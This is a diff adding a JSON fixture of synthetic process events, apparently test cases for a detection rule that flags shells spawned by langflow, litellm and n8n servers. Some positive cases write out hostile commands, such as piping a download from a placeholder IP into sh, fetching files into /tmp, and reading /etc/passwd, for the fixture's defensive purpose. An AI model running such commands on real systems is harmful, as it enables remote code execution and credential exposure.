@@ -1,0 +1,212 @@
+[
+  {
+    "expect_match": true,
+    "origin": "synthetic",
+    "event": {
+      "ParentImage": "/usr/local/bin/python3.12",
+      "ParentCommandLine": "/app/.venv/bin/python /app/.venv/bin/langflow run --host 0.0.0.0",
+      "Image": "/usr/bin/dash",
+      "CommandLine": "sh -c id"
+    }
+  },
+  {
+    "expect_match": true,
+    "origin": "synthetic",
+    "event": {
+      "ParentImage": "/usr/bin/python3.13",
+      "ParentCommandLine": "/usr/bin/python3.13 /usr/bin/litellm --port 4000",
+      "Image": "/usr/bin/dash",
+      "CommandLine": "/bin/sh -c whoami"
+    }
+  },
+  {
+    "expect_match": true,
+    "origin": "synthetic",
+    "event": {
+      "ParentImage": "/usr/local/bin/node",
+      "ParentCommandLine": "node /usr/local/bin/n8n",
+      "Image": "/bin/busybox",
+      "CommandLine": "/bin/sh -c curl -s http://198.51.100.7/a | sh"
+    }
+  },
+  {
+    "expect_match": true,
+    "origin": "synthetic",
+    "event": {
+      "ParentImage": "/usr/local/bin/node",
+      "ParentCommandLine": "node /usr/local/bin/n8n",
+      "Image": "/bin/sh",
+      "CommandLine": "/bin/sh -c cd /tmp && wget http://198.51.100.7/a"
+    }
+  },
+  {
+    "expect_match": true,
+    "origin": "synthetic",
+    "event": {
+      "ParentImage": "/usr/local/bin/node",
+      "ParentCommandLine": "/usr/local/bin/node /usr/local/lib/node_modules/@n8n/task-runner/dist/start.js",
+      "Image": "/usr/bin/dash",
+      "CommandLine": "sh -c id"
+    }
+  },
+  {
+    "expect_match": true,
+    "origin": "synthetic",
+    "event": {
+      "ParentImage": "/usr/local/bin/python3.12",
+      "ParentCommandLine": "/app/.venv/bin/python /app/.venv/bin/langflow run --host 0.0.0.0",
+      "Image": "/usr/bin/bash",
+      "CommandLine": "bash -c \"cat /etc/passwd\""
+    }
+  },
+  {
+    "expect_match": true,
+    "origin": "synthetic",
+    "event": {
+      "ParentImage": "/usr/local/bin/python3.12",
+      "ParentCommandLine": "/app/.venv/bin/python /app/.venv/bin/langflow run --host 0.0.0.0",
+      "Image": "/usr/bin/dash",
+      "CommandLine": "sh -c echo $(id)"
+    }
+  },
+  {
+    "expect_match": true,
+    "origin": "synthetic",
+    "event": {
+      "ParentImage": "/usr/local/bin/python3.12",
+      "ParentCommandLine": "/app/.venv/bin/python /app/.venv/bin/langflow run --host 0.0.0.0",
+      "Image": "/usr/bin/dash",
+      "CommandLine": "sh -c /usr/bin/id"
+    }
+  },
+  {
+    "expect_match": true,
+    "origin": "synthetic",
+    "event": {
+      "ParentImage": "/usr/local/bin/python3.12",
+      "ParentCommandLine": "/app/.venv/bin/python /app/.venv/bin/langflow run --host 0.0.0.0",
+      "Image": "/usr/bin/whoami",
+      "CommandLine": "whoami"
+    }
+  },
+  {
+    "expect_match": true,
+    "origin": "synthetic",
+    "event": {
+      "ParentImage": "/usr/local/bin/python3.12",
+      "ParentCommandLine": "/app/.venv/bin/python /app/.venv/bin/langflow run --host 0.0.0.0",
+      "Image": "/usr/bin/curl",
+      "CommandLine": "curl -o /tmp/a http://198.51.100.7/a"
+    }
+  },
+  {
+    "expect_match": false,
+    "origin": "synthetic",
+    "event": {
+      "ParentImage": "/usr/local/bin/python3.12",
+      "ParentCommandLine": "/app/.venv/bin/python /app/.venv/bin/langflow run --host 0.0.0.0",
+      "Image": "/usr/bin/uname",
+      "CommandLine": "uname -p"
+    }
+  },
+  {
+    "expect_match": false,
+    "origin": "synthetic",
+    "event": {
+      "ParentImage": "/usr/local/bin/python3.12",
+      "ParentCommandLine": "/app/.venv/bin/python /app/.venv/bin/langflow run --host 0.0.0.0",
+      "Image": "/usr/bin/dash",
+      "CommandLine": "/bin/sh -c /sbin/ldconfig -p 2>/dev/null"
+    }
+  },
+  {
+    "expect_match": false,
+    "origin": "synthetic",
+    "event": {
+      "ParentImage": "/usr/bin/python3.13",
+      "ParentCommandLine": "/usr/bin/python3.13 /usr/bin/litellm --port 4000",
+      "Image": "/usr/local/bin/node",
+      "CommandLine": "npx -y @modelcontextprotocol/server-fetch"
+    }
+  },
+  {
+    "expect_match": false,
+    "origin": "synthetic",
+    "event": {
+      "ParentImage": "/usr/bin/python3.13",
+      "ParentCommandLine": "/usr/bin/python3.13 /usr/bin/litellm --port 4000",
+      "Image": "/usr/local/bin/uvx",
+      "CommandLine": "uvx mcp-server-curl"
+    }
+  },
+  {
+    "expect_match": false,
+    "origin": "synthetic",
+    "event": {
+      "ParentImage": "/usr/local/bin/node",
+      "ParentCommandLine": "node /usr/local/bin/n8n",
+      "Image": "/bin/sh",
+      "CommandLine": "/bin/sh -c ffmpeg -i in.mp4 out.mp3"
+    }
+  },
+  {
+    "expect_match": false,
+    "origin": "synthetic",
+    "event": {
+      "ParentImage": "/usr/local/bin/node",
+      "ParentCommandLine": "node /usr/local/bin/n8n",
+      "Image": "/bin/sh",
+      "CommandLine": "/bin/sh -c convert in.png --id 5 --tool curl"
+    }
+  },
+  {
+    "expect_match": false,
+    "origin": "synthetic",
+    "event": {
+      "ParentImage": "/usr/local/bin/python3.12",
+      "ParentCommandLine": "/usr/bin/python3 /srv/shop/manage.py runserver",
+      "Image": "/usr/bin/dash",
+      "CommandLine": "sh -c id"
+    }
+  },
+  {
+    "expect_match": false,
+    "origin": "synthetic",
+    "event": {
+      "ParentImage": "/usr/bin/bash",
+      "ParentCommandLine": "bash /opt/n8n-backup.sh",
+      "Image": "/usr/bin/curl",
+      "CommandLine": "curl https://example.org/ping"
+    }
+  },
+  {
+    "expect_match": false,
+    "origin": "synthetic",
+    "event": {
+      "ParentImage": "/usr/bin/bash",
+      "ParentCommandLine": "bash /opt/litellm/start.sh",
+      "Image": "/usr/bin/dash",
+      "CommandLine": "sh -c id"
+    }
+  },
+  {
+    "expect_match": false,
+    "origin": "synthetic",
+    "event": {
+      "ParentImage": "/usr/local/bin/python3.12",
+      "ParentCommandLine": "/usr/bin/python3 /srv/mylangflow/run",
+      "Image": "/usr/bin/dash",
+      "CommandLine": "sh -c id"
+    }
+  },
+  {
+    "expect_match": false,
+    "origin": "synthetic",
+    "event": {
+      "ParentImage": "/usr/local/bin/python3.12",
+      "ParentCommandLine": "/usr/bin/python3 /srv/langflow-docs/build.py",
+      "Image": "/usr/bin/dash",
+      "CommandLine": "sh -c id"
+    }
+  }
+]
